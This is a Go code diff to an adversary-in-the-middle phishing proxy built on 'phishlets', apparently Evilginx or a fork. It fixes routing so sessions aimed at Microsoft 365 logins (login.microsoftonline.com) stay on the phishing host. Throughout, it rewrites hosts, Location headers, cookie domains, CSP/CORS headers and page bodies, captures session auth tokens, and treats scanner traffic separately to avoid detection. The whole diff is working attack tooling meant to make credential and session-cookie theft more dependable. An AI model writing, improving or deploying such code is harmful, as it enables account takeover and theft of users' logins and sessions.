@@ -430,8 +430,8 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					// scan other enabled phishlets. This handles the case where two phishlets
 					// share a phish subdomain and getPhishletByPhishHost picked the wrong one.
 					if err != nil {
-						for altSite := range p.cfg.phishlets {
-							if altSite == pl_name || !p.cfg.IsSiteEnabled(altSite) {
+						for _, altSite := range p.sortedEnabledPhishletNames() {
+							if altSite == pl_name {
 								continue
 							}
 							altCk := getSessionCookieName(altSite, p.cookieName)
@@ -641,7 +641,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 										session.RedirectURL = l.RedirectUrl
 									}
 									if session.RedirectURL != "" {
-										session.RedirectURL, _ = p.replaceUrlWithPhished(session.RedirectURL)
+										session.RedirectURL, _ = p.replaceUrlWithPhishedFor(pl, session.RedirectURL)
 									}
 									session.PhishLure = l
 									log.Debug("redirect URL (lure): %s", session.RedirectURL)
@@ -823,7 +823,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 						// handler. Do NOT rely solely on OnResponse rewriting — synthetic
 						// redirect responses may bypass it (e.g. when Turnstile is on and
 						// IsCaptchaDone is false, OnResponse returns early before rewriting).
-						if rewritten, ok := p.replaceUrlWithPhished(rurl); ok {
+						if rewritten, ok := p.replaceUrlWithPhishedFor(pl, rurl); ok {
 							rurl = rewritten
 						}
 						u, parseErr := url.Parse(rurl)
@@ -901,14 +901,14 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					}
 				}
 
-				if r_host, ok := p.replaceHostWithOriginal(req.Host); ok {
+				if r_host, ok := p.replaceHostWithOriginalFor(pl, req.Host); ok {
 					req.Host = r_host
 				}
 
 				origin := req.Header.Get("Origin")
 				if origin != "" {
 					if o_url, err := url.Parse(origin); err == nil {
-						if r_host, ok := p.replaceHostWithOriginal(o_url.Host); ok {
+						if r_host, ok := p.replaceHostWithOriginalFor(pl, o_url.Host); ok {
 							o_url.Host = r_host
 							req.Header.Set("Origin", o_url.String())
 						}
@@ -925,7 +925,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				xEmbeddingUri := req.Header.Get("X-Embedding-Uri")
 				if xEmbeddingUri != "" {
 					if o_url, err := url.Parse(xEmbeddingUri); err == nil {
-						if r_host, ok := p.replaceHostWithOriginal(o_url.Host); ok {
+						if r_host, ok := p.replaceHostWithOriginalFor(pl, o_url.Host); ok {
 							o_url.Host = r_host
 							req.Header.Set("X-Embedding-Uri", o_url.String())
 						}
@@ -935,7 +935,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				referer := req.Header.Get("Referer")
 				if referer != "" {
 					if o_url, err := url.Parse(referer); err == nil {
-						if r_host, ok := p.replaceHostWithOriginal(o_url.Host); ok {
+						if r_host, ok := p.replaceHostWithOriginalFor(pl, o_url.Host); ok {
 							o_url.Host = r_host
 							req.Header.Set("Referer", o_url.String())
 						}
@@ -1160,7 +1160,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				}
 
 				if pl != nil {
-					if r_host, ok := p.replaceHostWithOriginal(req.Host); ok {
+					if r_host, ok := p.replaceHostWithOriginalFor(pl, req.Host); ok {
 						for _, ic := range pl.intercept {
 							if ic.domain == r_host && ic.path.MatchString(req.URL.Path) {
 								return p.interceptRequest(req, ic.http_status, ic.body, ic.mime)
@@ -1241,20 +1241,35 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 			trigger := 0
 
-			p.replaceHeaderWithPhished(resp, "Access-Control-Allow-Origin")
+			// Resolve the phishlet from the session that made this request first.
+			// Two phishlets can share an original host (o365new and Msoft both use
+			// login.microsoftonline.com); falling back to the host map would let map
+			// iteration order rewrite one flow's response with the other's hosts.
+			req_hostname := strings.ToLower(resp.Request.Host)
+			var pl *Phishlet
+			if ps.PhishletName != "" {
+				if pp, err := p.cfg.GetPhishlet(ps.PhishletName); err == nil && p.cfg.IsSiteEnabled(pp.Name) {
+					pl = pp
+				}
+			}
+			if pl == nil {
+				pl = p.getPhishletByOrigHost(req_hostname)
+			}
+
+			p.replaceHeaderWithPhishedFor(pl, resp, "Access-Control-Allow-Origin")
 			// If the upstream response has no ACAO header (common for same-origin API
 			// endpoints like GetCredentialType) but the request has an Origin header,
 			// inject ACAO so the browser's CORS check passes for cross-origin XHR.
 			if resp.Header.Get("Access-Control-Allow-Origin") == "" {
 				if origin := resp.Request.Header.Get("Origin"); origin != "" {
-					phishedOrigin := p.replaceStringWithPhished(origin)
+					phishedOrigin := p.replaceStringWithPhishedFor(pl, origin)
 					resp.Header.Set("Access-Control-Allow-Origin", phishedOrigin)
 					resp.Header.Set("Access-Control-Allow-Credentials", "true")
 				}
 			}
-			p.replaceHeaderWithPhished(resp, "Content-Security-Policy")
-			p.replaceHeaderWithPhished(resp, "Content-Security-Policy-Report-Only")
-			p.replaceHeaderWithPhished(resp, "X-Frame-Options")
+			p.replaceHeaderWithPhishedFor(pl, resp, "Content-Security-Policy")
+			p.replaceHeaderWithPhishedFor(pl, resp, "Content-Security-Policy-Report-Only")
+			p.replaceHeaderWithPhishedFor(pl, resp, "X-Frame-Options")
 
 			redirect_set := false
 			if s, ok := p.sessions[ps.SessionId]; ok {
@@ -1272,8 +1287,6 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			// Turnstile challenges are served correctly via the redirect-pages feature
 			// (ServeRedirectPage in the NonproxyHandler path).
 
-			req_hostname := strings.ToLower(resp.Request.Host)
-
 			// Rewrite redirect Location headers back to the phishing host, except for
 			// crawler/scanner responses and for synthetic unauthorized-redirect
 			// responses. Those point at the real site (e.g. login.microsoftonline.com)
@@ -1283,7 +1296,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			is_unauth_redirect := resp.Header.Get("X-UnAuth-Redirect") == "1"
 			resp.Header.Del("X-UnAuth-Redirect")
 			if r_url, err := resp.Location(); err == nil {
-				_, matched := p.replaceHostWithPhished(r_url.Host)
+				_, matched := p.replaceHostWithPhishedFor(pl, r_url.Host)
 				log.Debug("locrewrite: req_host=%s status=%d loc=%s matched=%v unauth=%v scanner=%v",
 					req_hostname, resp.StatusCode, r_url.String(), matched, is_unauth_redirect, isScannerUA(resp.Request.UserAgent()))
 			}
@@ -1291,12 +1304,12 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				r_url, err := resp.Location()
 				if err == nil {
 					changed := false
-					if r_host, ok := p.replaceHostWithPhished(r_url.Host); ok {
+					if r_host, ok := p.replaceHostWithPhishedFor(pl, r_url.Host); ok {
 						r_host = p.applyLureHostname(r_host, ps)
 						r_url.Host = r_host
 						changed = true
 					}
-					if p.rewriteLocationQuery(r_url) {
+					if p.rewriteLocationQueryFor(pl, r_url) {
 						changed = true
 					}
 					// ask the provider to prompt on OAuth/SAML hops; the mode comes
@@ -1321,7 +1334,6 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				}
 			}
 
-			pl := p.getPhishletByOrigHost(req_hostname)
 			var auth_tokens map[string][]*CookieAuthToken
 			if pl != nil {
 				auth_tokens = pl.cookieAuthTokens
@@ -1369,7 +1381,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					}
 				}
 
-				ck.Domain, _ = p.replaceHostWithPhished(ck.Domain)
+				ck.Domain, _ = p.replaceHostWithPhishedFor(pl, ck.Domain)
 				ck.Domain = p.applyLureHostname(ck.Domain, ps)
 				resp.Header.Add("Set-Cookie", ck.String())
 			}
@@ -1512,79 +1524,88 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 			mime := strings.Split(resp.Header.Get("Content-type"), ";")[0]
 			if err == nil {
-				for site, pl := range p.cfg.phishlets {
-					if p.cfg.IsSiteEnabled(site) {
-						sfs, ok := pl.subfilters[req_hostname]
-						if ok {
-							for _, sf := range sfs {
-								var param_ok bool = true
-								if s, ok := p.sessions[ps.SessionId]; ok {
-									var params []string
-									for k := range s.Params {
-										params = append(params, k)
-									}
-									if len(sf.with_params) > 0 {
-										param_ok = false
-										for _, param := range sf.with_params {
-											if stringExists(param, params) {
-												param_ok = true
-												break
-											}
-										}
-									}
-								}
-								if stringExists(mime, sf.mime) && (!sf.redirect_only || sf.redirect_only && redirect_set) && param_ok {
-									re_s := sf.regexp
-									replace_s := sf.replace
-									phish_hostname, _ := p.replaceHostWithPhished(combineHost(sf.subdomain, sf.domain))
-									phish_sub, _ := p.getPhishSub(phish_hostname)
-
-									re_s = strings.Replace(re_s, "{hostname}", regexp.QuoteMeta(combineHost(sf.subdomain, sf.domain)), -1)
-									re_s = strings.Replace(re_s, "{subdomain}", regexp.QuoteMeta(sf.subdomain), -1)
-									re_s = strings.Replace(re_s, "{domain}", regexp.QuoteMeta(sf.domain), -1)
-									re_s = strings.Replace(re_s, "{basedomain}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
-									re_s = strings.Replace(re_s, "{hostname_regexp}", regexp.QuoteMeta(regexp.QuoteMeta(combineHost(sf.subdomain, sf.domain))), -1)
-									re_s = strings.Replace(re_s, "{subdomain_regexp}", regexp.QuoteMeta(sf.subdomain), -1)
-									re_s = strings.Replace(re_s, "{domain_regexp}", regexp.QuoteMeta(sf.domain), -1)
-									re_s = strings.Replace(re_s, "{basedomain_regexp}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
-									replace_s = strings.Replace(replace_s, "{hostname}", phish_hostname, -1)
-									replace_s = strings.Replace(replace_s, "{orig_hostname}", obfuscateDots(combineHost(sf.subdomain, sf.domain)), -1)
-									replace_s = strings.Replace(replace_s, "{orig_domain}", obfuscateDots(sf.domain), -1)
-									replace_s = strings.Replace(replace_s, "{subdomain}", phish_sub, -1)
-									replace_s = strings.Replace(replace_s, "{basedomain}", p.cfg.GetBaseDomain(), -1)
-									replace_s = strings.Replace(replace_s, "{hostname_regexp}", regexp.QuoteMeta(phish_hostname), -1)
-									replace_s = strings.Replace(replace_s, "{subdomain_regexp}", regexp.QuoteMeta(phish_sub), -1)
-									replace_s = strings.Replace(replace_s, "{basedomain_regexp}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
-									phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-									if ok {
-										replace_s = strings.Replace(replace_s, "{domain}", phishDomain, -1)
-										replace_s = strings.Replace(replace_s, "{domain_regexp}", regexp.QuoteMeta(phishDomain), -1)
-									}
-
-									if re, err := regexp.Compile(re_s); err == nil {
-										nb := re.ReplaceAllString(string(body), replace_s)
-										if nb != string(body) {
-											log.Debug("subfilter: host=%s search=%q replace=%q applied(len %d->%d)", req_hostname, sf.regexp, replace_s, len(body), len(nb))
-										}
-										body = []byte(nb)
-									} else {
-										log.Error("regexp failed to compile: `%s`", sf.regexp)
-									}
-								}
-							}
-						}
-
-						if stringExists(mime, p.auto_filter_mimes) {
-							for _, ph := range pl.proxyHosts {
-								if req_hostname == combineHost(ph.orig_subdomain, ph.domain) {
-									if ph.auto_filter {
-										body = p.patchUrls(pl, body, CONVERT_TO_PHISHING_URLS)
-									}
-								}
-							}
-						}
-						body = []byte(removeObfuscatedDots(string(body)))
+				var profiles []*Phishlet
+				if pl != nil {
+					profiles = []*Phishlet{pl}
+				} else {
+					for _, site := range p.sortedEnabledPhishletNames() {
+						profiles = append(profiles, p.cfg.phishlets[site])
 					}
+				}
+				for _, prof := range profiles {
+					if prof == nil {
+						continue
+					}
+					sfs, ok := prof.subfilters[req_hostname]
+					if ok {
+						for _, sf := range sfs {
+							var param_ok bool = true
+							if s, ok := p.sessions[ps.SessionId]; ok {
+								var params []string
+								for k := range s.Params {
+									params = append(params, k)
+								}
+								if len(sf.with_params) > 0 {
+									param_ok = false
+									for _, param := range sf.with_params {
+										if stringExists(param, params) {
+											param_ok = true
+											break
+										}
+									}
+								}
+							}
+							if stringExists(mime, sf.mime) && (!sf.redirect_only || sf.redirect_only && redirect_set) && param_ok {
+								re_s := sf.regexp
+								replace_s := sf.replace
+								phish_hostname, _ := p.replaceHostWithPhishedFor(prof, combineHost(sf.subdomain, sf.domain))
+								phish_sub, _ := p.getPhishSubFor(prof, phish_hostname)
+
+								re_s = strings.Replace(re_s, "{hostname}", regexp.QuoteMeta(combineHost(sf.subdomain, sf.domain)), -1)
+								re_s = strings.Replace(re_s, "{subdomain}", regexp.QuoteMeta(sf.subdomain), -1)
+								re_s = strings.Replace(re_s, "{domain}", regexp.QuoteMeta(sf.domain), -1)
+								re_s = strings.Replace(re_s, "{basedomain}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
+								re_s = strings.Replace(re_s, "{hostname_regexp}", regexp.QuoteMeta(regexp.QuoteMeta(combineHost(sf.subdomain, sf.domain))), -1)
+								re_s = strings.Replace(re_s, "{subdomain_regexp}", regexp.QuoteMeta(sf.subdomain), -1)
+								re_s = strings.Replace(re_s, "{domain_regexp}", regexp.QuoteMeta(sf.domain), -1)
+								re_s = strings.Replace(re_s, "{basedomain_regexp}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
+								replace_s = strings.Replace(replace_s, "{hostname}", phish_hostname, -1)
+								replace_s = strings.Replace(replace_s, "{orig_hostname}", obfuscateDots(combineHost(sf.subdomain, sf.domain)), -1)
+								replace_s = strings.Replace(replace_s, "{orig_domain}", obfuscateDots(sf.domain), -1)
+								replace_s = strings.Replace(replace_s, "{subdomain}", phish_sub, -1)
+								replace_s = strings.Replace(replace_s, "{basedomain}", p.cfg.GetBaseDomain(), -1)
+								replace_s = strings.Replace(replace_s, "{hostname_regexp}", regexp.QuoteMeta(phish_hostname), -1)
+								replace_s = strings.Replace(replace_s, "{subdomain_regexp}", regexp.QuoteMeta(phish_sub), -1)
+								replace_s = strings.Replace(replace_s, "{basedomain_regexp}", regexp.QuoteMeta(p.cfg.GetBaseDomain()), -1)
+								phishDomain, ok := p.cfg.GetSiteDomain(prof.Name)
+								if ok {
+									replace_s = strings.Replace(replace_s, "{domain}", phishDomain, -1)
+									replace_s = strings.Replace(replace_s, "{domain_regexp}", regexp.QuoteMeta(phishDomain), -1)
+								}
+
+								if re, err := regexp.Compile(re_s); err == nil {
+									nb := re.ReplaceAllString(string(body), replace_s)
+									if nb != string(body) {
+										log.Debug("subfilter: host=%s search=%q replace=%q applied(len %d->%d)", req_hostname, sf.regexp, replace_s, len(body), len(nb))
+									}
+									body = []byte(nb)
+								} else {
+									log.Error("regexp failed to compile: `%s`", sf.regexp)
+								}
+							}
+						}
+					}
+
+					if stringExists(mime, p.auto_filter_mimes) {
+						for _, ph := range prof.proxyHosts {
+							if req_hostname == combineHost(ph.orig_subdomain, ph.domain) {
+								if ph.auto_filter {
+									body = p.patchUrls(prof, body, CONVERT_TO_PHISHING_URLS)
+								}
+							}
+						}
+					}
+					body = []byte(removeObfuscatedDots(string(body)))
 				}
 
 				// Diagnostic for the class of bug that let the browser escape mid-flow:
@@ -2257,20 +2278,28 @@ func (p *HttpProxy) replaceHtmlParams(body string, lure_url string, params *map[
 }
 
 func (p *HttpProxy) replaceHeaderWithPhished(resp *http.Response, header string) {
+	p.replaceHeaderWithPhishedFor(nil, resp, header)
+}
+
+func (p *HttpProxy) replaceHeaderWithPhishedFor(pl *Phishlet, resp *http.Response, header string) {
 	if _, ok := resp.Header[header]; ok {
 		Hmap := resp.Header.Values(header)
 		for i, H := range Hmap {
-			Hmap[i] = p.replaceStringWithPhished(H)
+			Hmap[i] = p.replaceStringWithPhishedFor(pl, H)
 		}
 		resp.Header[header] = Hmap
 	}
 }
 
 func (p *HttpProxy) replaceStringWithPhished(str string) string {
+	return p.replaceStringWithPhishedFor(nil, str)
+}
+
+func (p *HttpProxy) replaceStringWithPhishedFor(pl *Phishlet, str string) string {
 	re_host := regexp.MustCompile(`\b([a-z0-9]([a-z0-9-]{0,61}[a-z0-9])?\.)+[a-z0-9][a-z0-9-]{0,61}[a-z0-9]\b`)
 
 	str = re_host.ReplaceAllStringFunc(str, func(s_host string) string {
-		if o_host, ok := p.replaceHostWithPhished(s_host); ok {
+		if o_host, ok := p.replaceHostWithPhishedFor(pl, s_host); ok {
 			return o_host
 		}
 		return s_host
@@ -2595,13 +2624,13 @@ func (p *HttpProxy) httpsWorker() {
 				return
 			}
 
-			if replaced, ok := p.replaceHostWithOriginal(hostname); ok {
-				hostname = replaced
-			} else if lurePl := p.getPhishletByPhishHost(hostname); lurePl != nil {
-				// Custom lure subdomain: route upstream via the phishlet's landing host
-				// so goproxy connects to the real server, not back to itself.
-				if landingHost := lurePl.GetLandingPhishHost(); landingHost != "" {
-					if orig, ok2 := p.replaceHostWithOriginal(landingHost); ok2 {
+			if connPl := p.getPhishletByPhishHost(hostname); connPl != nil {
+				if replaced, ok := p.replaceHostWithOriginalFor(connPl, hostname); ok {
+					hostname = replaced
+				} else if landingHost := connPl.GetLandingPhishHost(); landingHost != "" {
+					// Custom lure subdomain: route upstream via the phishlet's landing host
+					// so goproxy connects to the real server, not back to itself.
+					if orig, ok2 := p.replaceHostWithOriginalFor(connPl, landingHost); ok2 {
 						hostname = orig
 					}
 				}
@@ -2623,13 +2652,29 @@ func (p *HttpProxy) httpsWorker() {
 	}
 }
 
-func (p *HttpProxy) getPhishletByOrigHost(hostname string) *Phishlet {
-	for site, pl := range p.cfg.phishlets {
+// sortedEnabledPhishletNames keeps host resolution deterministic when two
+// enabled phishlets share an original host (o365new and Msoft both declare
+// login.microsoftonline.com). Map iteration order must never decide a route.
+func (p *HttpProxy) sortedEnabledPhishletNames() []string {
+	names := make([]string, 0, len(p.cfg.phishlets))
+	for site := range p.cfg.phishlets {
 		if p.cfg.IsSiteEnabled(site) {
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.orig_subdomain, ph.domain) {
-					return pl
-				}
+			names = append(names, site)
+		}
+	}
+	sort.Strings(names)
+	return names
+}
+
+func (p *HttpProxy) getPhishletByOrigHost(hostname string) *Phishlet {
+	for _, site := range p.sortedEnabledPhishletNames() {
+		pl := p.cfg.phishlets[site]
+		if pl == nil {
+			continue
+		}
+		for _, ph := range pl.proxyHosts {
+			if hostname == combineHost(ph.orig_subdomain, ph.domain) {
+				return pl
 			}
 		}
 	}
@@ -2667,8 +2712,9 @@ func (p *HttpProxy) bitmPhishletFor(host string) *Phishlet {
 	if rest == host {
 		return nil
 	}
-	for site, pl := range p.cfg.phishlets {
-		if !pl.Bitm || !p.cfg.IsSiteEnabled(site) {
+	for _, site := range p.sortedEnabledPhishletNames() {
+		pl := p.cfg.phishlets[site]
+		if pl == nil || !pl.Bitm {
 			continue
 		}
 		if d, ok := p.cfg.GetSiteDomain(pl.Name); ok && strings.EqualFold(d, rest) {
@@ -2679,16 +2725,18 @@ func (p *HttpProxy) bitmPhishletFor(host string) *Phishlet {
 }
 
 func (p *HttpProxy) getPhishletByPhishHost(hostname string) *Phishlet {
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
-			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return pl
-				}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		pl := p.cfg.phishlets[site]
+		if pl == nil {
+			continue
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
+		if !ok {
+			continue
+		}
+		for _, ph := range pl.proxyHosts {
+			if hostname == combineHost(ph.phish_subdomain, phishDomain) {
+				return pl
 			}
 		}
 	}
@@ -2708,6 +2756,10 @@ func (p *HttpProxy) getPhishletByPhishHost(hostname string) *Phishlet {
 }
 
 func (p *HttpProxy) replaceHostWithOriginal(hostname string) (string, bool) {
+	return p.replaceHostWithOriginalFor(nil, hostname)
+}
+
+func (p *HttpProxy) replaceHostWithOriginalFor(pl *Phishlet, hostname string) (string, bool) {
 	if hostname == "" {
 		return hostname, false
 	}
@@ -2716,17 +2768,30 @@ func (p *HttpProxy) replaceHostWithOriginal(hostname string) (string, bool) {
 		prefix = "."
 		hostname = hostname[1:]
 	}
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
+	match := func(prof *Phishlet) (string, bool) {
+		if prof == nil {
+			return "", false
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(prof.Name)
+		if !ok {
+			return "", false
+		}
+		for _, ph := range prof.proxyHosts {
+			if hostname == combineHost(ph.phish_subdomain, phishDomain) {
+				return prefix + combineHost(ph.orig_subdomain, ph.domain), true
 			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return prefix + combineHost(ph.orig_subdomain, ph.domain), true
-				}
-			}
+		}
+		return "", false
+	}
+	if pl != nil {
+		if orig, ok := match(pl); ok {
+			return orig, true
+		}
+		return hostname, false
+	}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		if orig, ok := match(p.cfg.phishlets[site]); ok {
+			return orig, true
 		}
 	}
 	return hostname, false
@@ -2751,23 +2816,35 @@ func stripHostPort(host string) string {
 // URL-encoded; rewriting only the Location host never sees those, so the flow
 // leaves the phish on the next hop.
 func (p *HttpProxy) rewriteLocationQuery(u *url.URL) bool {
+	return p.rewriteLocationQueryFor(nil, u)
+}
+
+func (p *HttpProxy) rewriteLocationQueryFor(pl *Phishlet, u *url.URL) bool {
 	if u.RawQuery == "" {
 		return false
+	}
+	var profiles []*Phishlet
+	if pl != nil {
+		profiles = []*Phishlet{pl}
+	} else {
+		for _, site := range p.sortedEnabledPhishletNames() {
+			profiles = append(profiles, p.cfg.phishlets[site])
+		}
 	}
 	q := u.Query()
 	changed := false
 	for k, vals := range q {
 		for i, v := range vals {
 			nv := v
-			for site, pl := range p.cfg.phishlets {
-				if !p.cfg.IsSiteEnabled(site) {
+			for _, prof := range profiles {
+				if prof == nil {
 					continue
 				}
-				phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
+				phishDomain, ok := p.cfg.GetSiteDomain(prof.Name)
 				if !ok {
 					continue
 				}
-				for _, ph := range pl.proxyHosts {
+				for _, ph := range prof.proxyHosts {
 					orig := combineHost(ph.orig_subdomain, ph.domain)
 					phish := combineHost(ph.phish_subdomain, phishDomain)
 					nv = strings.ReplaceAll(nv, "https://"+orig, "https://"+phish)
@@ -2791,6 +2868,10 @@ func (p *HttpProxy) rewriteLocationQuery(u *url.URL) bool {
 }
 
 func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
+	return p.replaceHostWithPhishedFor(nil, hostname)
+}
+
+func (p *HttpProxy) replaceHostWithPhishedFor(pl *Phishlet, hostname string) (string, bool) {
 	if hostname == "" {
 		return hostname, false
 	}
@@ -2800,29 +2881,46 @@ func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
 		hostname = hostname[1:]
 	}
 	hostname = stripHostPort(hostname)
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
+	match := func(prof *Phishlet) (string, bool) {
+		if prof == nil {
+			return "", false
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(prof.Name)
+		if !ok {
+			return "", false
+		}
+		for _, ph := range prof.proxyHosts {
+			if hostname == combineHost(ph.orig_subdomain, ph.domain) {
+				return prefix + combineHost(ph.phish_subdomain, phishDomain), true
 			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.orig_subdomain, ph.domain) {
-					return prefix + combineHost(ph.phish_subdomain, phishDomain), true
-				}
-				if hostname == ph.domain {
-					return prefix + phishDomain, true
-				}
+			if hostname == ph.domain {
+				return prefix + phishDomain, true
 			}
+		}
+		return "", false
+	}
+	if pl != nil {
+		if phish, ok := match(pl); ok {
+			return phish, true
+		}
+		return hostname, false
+	}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		if phish, ok := match(p.cfg.phishlets[site]); ok {
+			return phish, true
 		}
 	}
 	return hostname, false
 }
 
 func (p *HttpProxy) replaceUrlWithPhished(u string) (string, bool) {
+	return p.replaceUrlWithPhishedFor(nil, u)
+}
+
+func (p *HttpProxy) replaceUrlWithPhishedFor(pl *Phishlet, u string) (string, bool) {
 	r_url, err := url.Parse(u)
 	if err == nil {
-		if r_host, ok := p.replaceHostWithPhished(r_url.Host); ok {
+		if r_host, ok := p.replaceHostWithPhishedFor(pl, r_url.Host); ok {
 			r_url.Host = r_host
 			return r_url.String(), true
 		}
@@ -2875,16 +2973,18 @@ func (p *HttpProxy) forceLoginPrompt(u *url.URL, mode string) bool {
 }
 
 func (p *HttpProxy) getPhishDomain(hostname string) (string, bool) {
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
-			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return phishDomain, true
-				}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		pl := p.cfg.phishlets[site]
+		if pl == nil {
+			continue
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
+		if !ok {
+			continue
+		}
+		for _, ph := range pl.proxyHosts {
+			if hostname == combineHost(ph.phish_subdomain, phishDomain) {
+				return phishDomain, true
 			}
 		}
 	}
@@ -2904,33 +3004,52 @@ func (p *HttpProxy) getPhishDomain(hostname string) (string, bool) {
 }
 
 func (p *HttpProxy) getPhishSub(hostname string) (string, bool) {
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
+	return p.getPhishSubFor(nil, hostname)
+}
+
+func (p *HttpProxy) getPhishSubFor(pl *Phishlet, hostname string) (string, bool) {
+	match := func(prof *Phishlet) (string, bool) {
+		if prof == nil {
+			return "", false
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(prof.Name)
+		if !ok {
+			return "", false
+		}
+		for _, ph := range prof.proxyHosts {
+			if hostname == combineHost(ph.phish_subdomain, phishDomain) {
+				return ph.phish_subdomain, true
 			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return ph.phish_subdomain, true
-				}
-			}
+		}
+		return "", false
+	}
+	if pl != nil {
+		if sub, ok := match(pl); ok {
+			return sub, true
+		}
+		return "", false
+	}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		if sub, ok := match(p.cfg.phishlets[site]); ok {
+			return sub, true
 		}
 	}
 	return "", false
 }
 
 func (p *HttpProxy) handleSession(hostname string) bool {
-	for site, pl := range p.cfg.phishlets {
-		if p.cfg.IsSiteEnabled(site) {
-			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
-			if !ok {
-				continue
-			}
-			for _, ph := range pl.proxyHosts {
-				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return true
-				}
+	for _, site := range p.sortedEnabledPhishletNames() {
+		pl := p.cfg.phishlets[site]
+		if pl == nil {
+			continue
+		}
+		phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
+		if !ok {
+			continue
+		}
+		for _, ph := range pl.proxyHosts {
+			if hostname == combineHost(ph.phish_subdomain, phishDomain) {
+				return true
 			}
 		}
 	}
